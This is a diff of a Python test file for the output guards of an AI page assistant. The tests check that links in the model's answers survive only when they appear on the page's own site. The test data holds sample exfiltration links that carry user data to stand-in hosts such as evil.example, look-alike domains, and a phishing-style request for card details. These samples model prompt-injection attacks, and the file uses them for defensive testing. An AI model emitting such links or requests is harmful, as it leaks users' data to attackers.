@@ -6,7 +6,7 @@ from pydantic import SecretStr
 from app.agent.prompts import build_messages, spotlight
 from app.config import get_settings
 from app.repository import ChunkRecord
-from app.security.guards import output_guard, scrub
+from app.security.guards import output_guard, safe_links, scrub
 from tests.test_api import SMALL, ask
 
 FACTS = "The Pro plan costs $12 per month. The Business plan adds SSO."
@@ -65,19 +65,58 @@ def test_scrub_leaves_ordinary_text_alone(benign):
 
 
 # ---------------------------------------------------------------- output guard
+SITE = {"nimbus.example"}
+PAGE = """See [the docs](https://docs.nimbus.example/a), [Notes (app)](https://nimbus.example/wiki/Notes_\\(app\\)) and
+<https://nimbus.example/b?id=7&amp;tab=x>. Prices: nimbus.example/pricing. Übersicht: https://nimbus.example/über
+Renew at https://nimbus-billing.evil.example/renew."""
+
+
+@pytest.mark.parametrize(
+    "link",
+    [
+        "https://docs.nimbus.example/a",
+        "https://www.docs.nimbus.example/a/",
+        "https://nimbus.example/wiki/Notes_(app)",
+        "https://nimbus.example/b?id=7&tab=x",
+        "https://nimbus.example/pricing",  # the page writes it without https://
+        "https://nimbus.example/%C3%BCber",
+        "https://nimbus.example",  # the site's front page
+    ],
+)
+def test_links_written_on_the_page_stay(link):
+    for answer in (f"See [this]({link}) [c0].", f"See {link}."):
+        links = safe_links(answer, SITE, [PAGE])
+        assert link in links and output_guard(answer, links) == (answer, [])
+
+
+@pytest.mark.parametrize(
+    "link",
+    [
+        "https://nimbus.example/?q=my-budget-is-500",
+        "https://nimbus.example/my-budget-is-500",
+        "https://my-budget-is-500.nimbus.example/",
+        "https://my-budget-is-500@nimbus.example/pricing",
+        "https://nimbus.example/pricing#my-budget-is-500",
+        "https://nimbus.example/PRICING",  # the case of a path reaches the server, so it can carry data
+        "https://nimbus.example/%70ricing",  # so can the way a letter is written
+        "https://nimbus.example/pric",  # the start of a real address isn't that address
+        "https://nimbus-billing.evil.example/renew",  # on the page, but not the page's site
+        "https://nimbus.example.evil.com/x",  # look-alike
+    ],
+)
+def test_links_the_model_made_up_are_removed(link):
+    """Even when the page itself is the attacker's: a link with the user's words in it isn't on any page."""
+    assert safe_links(f"[here]({link}) {link}", SITE, [PAGE]) == []
+    assert output_guard(f"Go [here]({link}) now", [])[0] == "Go here now"
+    clean, w = output_guard(f"Go to {link}, or <{link}>.", [])
+    assert clean == "Go to [link removed], or <[link removed]>." and w[0]["type"] == "output_guard"
+
+
 def test_output_guard():
-    clean, w = output_guard("Pro is $12 [c0]. ![s](https://evil.example/p?q=secret)", {"nimbus.example"})
+    clean, w = output_guard("Pro is $12 [c0]. ![s](https://evil.example/p?q=secret)", [])
     assert clean == "Pro is $12 [c0]. " and w[0]["type"] == "output_guard"
-    clean, _ = output_guard("Renew at https://nimbus-billing.evil.example/renew now", {"nimbus.example"})
-    assert clean == "Renew at [link removed] now"
-    clean, w = output_guard(
-        "See [docs](https://docs.nimbus.example/a) and https://nimbus.example/b.", {"nimbus.example"}
-    )
-    assert clean == "See [docs](https://docs.nimbus.example/a) and https://nimbus.example/b." and w == []
-    _, w = output_guard("You must re-enter your card details to keep your notes.", {"nimbus.example"})
+    _, w = output_guard("You must re-enter your card details to keep your notes.", [])
     assert [x["type"] for x in w] == ["suspicious_request"]
-    clean, _ = output_guard("Go to [here](https://nimbus.example.evil.com/x)", {"nimbus.example"})
-    assert clean == "Go to here"  # look-alike host is not the page's site
 
 
 # ---------------------------------------------------------------- wiring
@@ -114,6 +153,20 @@ def test_output_guard_cleans_the_stored_answer(client, auth, fake_llm, monkeypat
     tid = dict(events)["done"]["thread_id"]
     memory = get_graph().get_state({"configurable": {"thread_id": tid}}).values["messages"][-1].content
     assert "evil.example" not in memory
+
+
+def test_the_panel_is_told_which_links_it_may_open(client, auth, fake_llm):
+    page = {
+        **SMALL,
+        "url": "https://acme.example/docs",
+        "markdown": SMALL["markdown"] + "\n\n[Plans](/x) https://acme.example/plans",
+    }
+    fake_llm.answer = "Pro is $12 [c0]. [Plans](https://acme.example/plans) [More](https://acme.example/?q=my-budget)"
+    pid = client.post("/v1/pages/ingest", json=page, headers=auth).json()["page_id"]
+    for _ in range(2):  # the second time from the answer cache
+        done = dict(ask(client, auth, pid, "How much is Pro?"))["done"]
+        assert done["links"] == ["https://acme.example/plans"]
+    assert done["cached"]
 
 
 # ---------------------------------------------------------------- LLM scanner (production detector)
